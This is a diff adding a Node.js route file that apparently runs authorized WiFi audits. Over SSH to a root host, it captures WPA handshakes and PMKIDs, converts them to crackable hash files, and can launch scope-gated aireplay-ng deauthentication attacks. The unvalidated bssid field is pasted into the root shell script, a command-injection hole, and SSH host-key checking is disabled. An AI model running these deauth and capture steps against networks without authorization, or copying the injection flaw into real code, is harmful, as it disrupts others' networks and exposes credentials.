@@ -1,0 +1,228 @@
+// routes/wifi.js — WiFi audit capture orchestration (SOC, 2026-12-01)
+//
+// Wires the VERIFIED capture chain (wifi-research-pipeline.md §4) to the app:
+//   GET  /soc/wifi/interfaces       — bridge-01 radios with roles (lifeline/attack/lab)
+//   POST /soc/wifi/capture          — run the capture (passive | reauth | deauth) + convert to .16800
+//
+// Radios live on bridge-01 METAL (the bridge container is a cloud VM with no radios);
+// commands run there over SSH exactly like the terminal sessions do.
+//
+// GATES (server-side, standing bar 2026-12-01):
+//   - the lifeline card (wlp0s20f3 / c4:23:60:da:c6:40) is NEVER capturable
+//   - "deauth" mode requires an engagement whose scope NAMES the target bssid/ssid
+//     (third-party networks run only on readable owner-signed scope / client SOW)
+//   - "reauth" mode is lab-only (restarts our own OZZU-TEST client on the hwsim radios)
+"use strict";
+
+const { spawn } = require("child_process");
+
+const ATTACK_HOST = "root@10.9.0.5";          // bridge-01 metal
+const LIFELINE_MAC = "c4:23:60:da:c6:40";     // wlp0s20f3 — connectivity card, never touched
+const ATTACK_MAC = "bc:ec:23:01:06:a4";       // RTL8812AU USB (wlxbcec230106a4 — rename pending KK approval)
+const LAB_CLIENT_CONF = "/home/gcp/ozzu/private/wifi-audit/evidence/lab-2026-12-01/wpa-client.conf";
+const EVIDENCE_ROOT = "/home/gcp/ozzu/private/wifi-audit/evidence/captures";
+const LAB_IFACE = "wlan1";                    // lab client radio (hwsim)
+
+function runSsh(script, timeoutMs = 240000) {
+  return new Promise((resolve) => {
+    const child = spawn("ssh", [
+      "-o", "BatchMode=yes", "-o", "ConnectTimeout=8", "-o", "StrictHostKeyChecking=no",
+      ATTACK_HOST, "bash", "-s",
+    ], { stdio: ["pipe", "pipe", "pipe"] });
+    let out = "", err = "";
+    const t = setTimeout(() => { try { child.kill("SIGKILL"); } catch (e) {} }, timeoutMs);
+    child.stdout.on("data", (c) => { out += c; });
+    child.stderr.on("data", (c) => { err += c; });
+    child.on("error", (e) => { clearTimeout(t); resolve({ ok: false, error: String((e && e.message) || e) }); });
+    child.on("close", (code) => { clearTimeout(t); resolve({ ok: code === 0, code, out: out.slice(0, 400000), err: err.slice(0, 20000) }); });
+    child.stdin.write(script);
+    child.stdin.end();
+  });
+}
+
+const IFACE_LIST_SCRIPT = `
+for i in /sys/class/net/*; do
+  n=\$(basename \$i)
+  mac=\$(cat \$i/address 2>/dev/null)
+  st=\$(cat \$i/operstate 2>/dev/null)
+  drv=""; [ -e \$i/device/driver ] && drv=\$(basename \$(readlink \$i/device/driver) 2>/dev/null)
+  phy=""; [ -e \$i/wireless ] && phy=\$(cat \$i/phy80211/name 2>/dev/null)
+  type=""; chan=""
+  if [ -n "\$phy" ]; then
+    info=\$(iw dev \$n info 2>/dev/null)
+    type=\$(echo "\$info" | awk '/type /{print \$2}')
+    chan=\$(echo "\$info" | grep -oE 'channel [0-9]+' | head -1 | awk '{print \$2}')
+  fi
+  role="other"
+  [ "\$mac" = "${LIFELINE_MAC}" ] && role="lifeline"
+  [ "\$mac" = "${ATTACK_MAC}" ] && role="attack"
+  case "\$mac" in 02:00:00:00:*) role="lab";; esac
+  echo "\$n|\$mac|\$st|\$drv|\$type|\$chan|\$role"
+done
+`;
+
+module.exports = function wifiRoutes(ctx) {
+  const { sendJSON, parseBody, db, requireAuth } = ctx;
+
+  return async function wifiHandler(req, res, pathname) {
+    // ── GET /soc/wifi/interfaces ──
+    if (req.method === "GET" && pathname === "/soc/wifi/interfaces") {
+      if (!requireAuth(req, res)) return true;
+      const r = await runSsh(IFACE_LIST_SCRIPT, 30000);
+      if (!r.ok) { sendJSON(res, 502, { error: "bridge-01 unreachable", detail: (r.error || r.err || "").slice(0, 300) }); return true; }
+      const ifaces = r.out.split("\n").map((l) => l.trim()).filter(Boolean).map((l) => {
+        const [name, mac, state, driver, type, channel, role] = l.split("|");
+        return {
+          name, mac, state, driver, type,
+          channel: channel ? parseInt(channel, 10) : null,
+          role,
+          capturable: role !== "lifeline",
+        };
+      });
+      sendJSON(res, 200, { host: "bridge-01", lifeline_mac: LIFELINE_MAC, count: ifaces.length, interfaces: ifaces });
+      return true;
+    }
+
+    // ── POST /soc/wifi/capture ──
+    if (req.method === "POST" && pathname === "/soc/wifi/capture") {
+      if (!requireAuth(req, res)) return true;
+      let body;
+      try { body = await parseBody(req); } catch (e) { sendJSON(res, 400, { error: "bad body" }); return true; }
+      const iface = String(body.iface || "").trim();
+      const channel = String(body.channel || "6a").trim();
+      const mode = String(body.mode || "passive").trim();
+      const seconds = Math.min(600, Math.max(10, parseInt(body.seconds, 10) || 60));
+      const bssid = String(body.bssid || "").trim();
+      const engagementId = String(body.engagement_id || "").trim();
+
+      if (!iface) { sendJSON(res, 400, { error: "iface required (GET /soc/wifi/interfaces)" }); return true; }
+      if (!/^[A-Za-z0-9_.-]+$/.test(iface)) { sendJSON(res, 400, { error: "invalid iface name" }); return true; }
+      if (!/^[0-9]{1,3}[a-e]?$/.test(channel)) { sendJSON(res, 400, { error: "invalid channel (e.g. 6a, 36b)" }); return true; }
+      if (!["passive", "reauth", "deauth"].includes(mode)) { sendJSON(res, 400, { error: "mode must be passive | reauth | deauth" }); return true; }
+
+      // lifeline is never capturable
+      if (iface === "wlp0s20f3") {
+        sendJSON(res, 403, { error: "wlp0s20f3 is the CONNECTIVITY card — capture on it is forbidden (it would cut the mgmt lifeline)" });
+        return true;
+      }
+
+      // deauth mode: engagement scope must NAME the target (standing bar 2026-12-01)
+      if (mode === "deauth") {
+        if (!engagementId) { sendJSON(res, 403, { error: "deauth mode requires engagement_id whose scope names the target (owner-signed scope or client SOW)" }); return true; }
+        const e = await db.query(`SELECT scope FROM engagements WHERE id = $1`, [engagementId]);
+        const scopeText = JSON.stringify((e.rows[0] && e.rows[0].scope) || "").toLowerCase();
+        const namesTarget = (bssid && scopeText.includes(bssid.toLowerCase())) ||
+          (body.ssid && scopeText.includes(String(body.ssid).toLowerCase()));
+        if (!namesTarget) {
+          sendJSON(res, 403, { error: "engagement scope does not name this bssid/ssid — third-party capture/deauth needs READABLE owner-signed authorization (template: private/wifi-audit/AUTORIZACION-PLANTILLA.md)" });
+          return true;
+        }
+      }
+
+      const ts = new Date().toISOString().replace(/[:T]/g, "-").slice(0, 19);
+      const wdir = `${EVIDENCE_ROOT}/${ts}-${iface}`;
+      const chanOpt = channel; // already validated
+
+      let reauthBlock = "";
+      if (mode === "reauth") {
+        reauthBlock = `
+# lab-only re-auth trigger: restart OUR OWN OZZU-TEST client (never touches third parties)
+if [ -f "${LAB_CLIENT_CONF}" ]; then
+  pkill -f "wpa_supplicant.*${LAB_IFACE}" 2>/dev/null || true
+  sleep 1
+  wpa_supplicant -B -i ${LAB_IFACE} -c ${LAB_CLIENT_CONF}
+fi
+`;
+      }
+
+      let deauthBlock = "";
+      if (mode === "deauth") {
+        deauthBlock = `
+# targeted deauth escalation (scope-gated server-side); airmon-style monitor on the SAME iface
+if ! which aireplay-ng >/dev/null 2>&1; then
+  echo "DEAUTH-TOOL-MISSING"
+  exit 3
+fi
+BSSID=${bssid}
+( for k in \$(seq 1 \$(( ${seconds} / 10 ))); do aireplay-ng -0 2 -a "\$BSSID" ${iface} >/dev/null 2>&1; sleep 10; done ) &
+DB=$!
+`;
+      }
+
+      const script = `
+set -u
+W=${wdir}
+mkdir -p "\$W"
+PREV_TYPE=\$(iw dev ${iface} info 2>/dev/null | awk '/type /{print \$2}')
+PREV_UP=""; ip link show ${iface} | grep -q "state UP" && PREV_UP=yes
+cleanup() {
+  ip link set ${iface} down 2>/dev/null || true
+  iw dev ${iface} set type managed 2>/dev/null || true
+  [ -n "\$PREV_UP" ] && ip link set ${iface} up 2>/dev/null || true
+}
+trap cleanup EXIT
+ip link set ${iface} down 2>/dev/null || true
+iw dev ${iface} set type monitor 2>/dev/null || true
+ip link set ${iface} up
+hcxdumptool -i ${iface} -c ${chanOpt} --exitoneapol=3 --tot=1 -w "\$W/hs.pcapng" </dev/null > "\$W/cap.log" 2>&1 &
+H=\$!
+sleep 3
+${reauthBlock}
+${deauthBlock}
+for i in \$(seq 1 \$(( ${seconds} / 2 ))); do kill -0 \$H 2>/dev/null || break; sleep 2; done
+kill -INT \$H 2>/dev/null || true
+${mode === "deauth" ? 'kill $DB 2>/dev/null || true' : ""}
+sleep 2
+hcxpcapngtool -o "\$W/hs.16800" "\$W/hs.pcapng" > "\$W/conv.log" 2>&1 || true
+echo "DIR=\$W"
+echo "PKTS=\$(grep -oE '^[0-9]+ Packet' "\$W/cap.log" | head -1)"
+echo "EXITREASON=\$(tail -3 "\$W/cap.log" | tr '\\n' ' ')"
+if [ -s "\$W/hs.16800" ]; then
+  echo "HASHLINES=\$(wc -l < "\$W/hs.16800")"
+  echo "EAPOL=\$(grep -cE 'EAPOL pairs written' "\$W/conv.log" || true)"
+  echo "PMKID=\$(grep -c 'PMKID' "\$W/conv.log" || true)"
+  echo "HASHHEAD=\$(head -c 96 "\$W/hs.16800")"
+  HX=\$(awk -F'*' 'NR==1{print \$6}' "\$W/hs.16800")
+  echo "SSIDHEX=\$HX"
+  echo "SSID=\$(printf '%s' "\$HX" | xxd -r -p 2>/dev/null || python3 -c 'import sys; print(bytes.fromhex(sys.argv[1]).decode(errors="replace"))' "\$HX" 2>/dev/null || echo "\$HX")"
+else
+  echo "HASHLINES=0"
+  echo "EAPOL=0"
+  echo "PMKID=0"
+  echo "CONVLOG=\$(grep -E 'EAPOL|PMKID|written' "\$W/conv.log" | head -4 | tr '\\n' ' ')"
+fi
+`;
+
+      const r = await runSsh(script, (seconds + 90) * 1000);
+      if (!r.ok) {
+        if (r.out.includes("DEAUTH-TOOL-MISSING")) {
+          sendJSON(res, 501, { error: "deauth tooling (aircrack-ng) is not installed on bridge-01 — install it first (needs KK approval)", detail: r.out.slice(0, 300) });
+          return true;
+        }
+        sendJSON(res, 502, { error: "capture failed on bridge-01", detail: (r.err || r.out || "").slice(0, 400) });
+        return true;
+      }
+      const kv = {};
+      for (const line of r.out.split("\n")) {
+        const m = line.match(/^([A-Z]+)=(.*)$/);
+        if (m) kv[m[1]] = m[2];
+      }
+      sendJSON(res, 200, {
+        host: "bridge-01", iface, mode, channel: chanOpt, seconds,
+        dir: kv.DIR || null,
+        packets: kv.PKTS || null,
+        exit_reason: kv.EXITREASON || null,
+        hash_lines: parseInt(kv.HASHLINES || "0", 10),
+        eapol: parseInt(kv.EAPOL || "0", 10),
+        pmkid: parseInt(kv.PMKID || "0", 10),
+        ssid: kv.SSID || null,
+        hash_head: kv.HASHHEAD || null,
+        convert_log: kv.CONVLOG || null,
+        captured: parseInt(kv.HASHLINES || "0", 10) > 0,
+      });
+      return true;
+    }
+
+    return false;
+  };
+};
